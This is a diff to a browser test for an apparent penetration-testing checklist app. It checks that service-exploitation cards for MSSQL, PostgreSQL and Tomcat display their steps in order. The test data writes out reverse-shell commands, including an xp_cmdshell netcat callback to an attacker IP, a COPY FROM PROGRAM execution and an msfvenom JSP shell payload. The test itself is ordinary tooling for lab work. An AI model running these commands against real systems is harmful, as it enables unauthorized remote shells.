@@ -12,10 +12,11 @@ EXPL = 'Standalone: Service Exploitation'
 chk = Checks()
 
 with atlas() as (page, js, qsa, texts, attrs, errors):
-    js("""state={version:2,active:0,workspaces:[{...fresh('ERA'),target:'192.168.119.96',
+    js("""state={version:2,active:0,workspaces:[{...fresh('ERA'),target:'192.168.119.96',attacker:'192.168.45.173',
           ports:[{port:'135',open:true},{port:'139',open:true},{port:'445',open:true},
-                 {port:'2049',open:true},{port:'3306',open:true},{port:'5432',open:true},
-                 {port:'5985',open:true},{port:'6379',open:true}]}],
+                 {port:'1433',open:true},{port:'2049',open:true},{port:'3306',open:true},
+                 {port:'5432',open:true},{port:'5985',open:true},{port:'6379',open:true},
+                 {port:'8080',open:true}]}],
           loot:{creds:[],flags:[]},domainChecks:{},credVal:{}};
           indexTaskScope();save();fields();renderAll();""")
     page.wait_for_timeout(1200)
@@ -78,6 +79,23 @@ with atlas() as (page, js, qsa, texts, attrs, errors):
         js(f"[...document.querySelectorAll('{card} .access-chip')].find(b=>b.textContent===arguments[0]).click()", chosen)
         visible = js(f"return [...document.querySelectorAll('{card} .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('.cmd-code')?.textContent||'').join('\\n')")
         chk(f'{cid}: {chosen} shows its route and hides unrelated work', present in visible and absent not in visible, visible[:500])
+
+    for cid, chosen, steps in [
+        ('v6-exp-mssql', '1 · Sysadmin', ['xp_cmdshell whoami', 'rlwrap nc -lvnp 4444',
+                                         'upload /usr/share/windows-binaries/nc.exe',
+                                         'xp_cmdshell C:\\Users\\Public\\nc.exe 192.168.45.173 4444 -e cmd.exe']),
+        ('v6-exp-postgres', 'Program execution', ["COPY atlas_cmd FROM PROGRAM 'id'", 'rlwrap nc -lvnp 4444',
+                                                   'COPY (SELECT']),
+        ('v6-exp-tomcat', 'Manager access', ['msfvenom -p java/jsp_shell_reverse_tcp',
+                                             'manager/text/deploy', 'rlwrap nc -lvnp 4444', '/rev/']),
+    ]:
+        js("jumpToCard(arguments[0])", cid)
+        card = f'.task-card[data-id="{cid}"]'
+        js(f"[...document.querySelectorAll('{card} .access-chip')].find(b=>b.textContent===arguments[0]).click()", chosen)
+        visible = js(f"return [...document.querySelectorAll('{card} .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('.cmd-code')?.textContent||'').join('\\n')")
+        positions = [visible.find(step) for step in steps]
+        chk(f'{cid}: proof, listener and callback appear in order', all(p >= 0 for p in positions)
+            and positions == sorted(positions), str(positions) + ' :: ' + visible[:500])
     chk('no JS errors', not errors, str(errors))
 
 chk.finish()
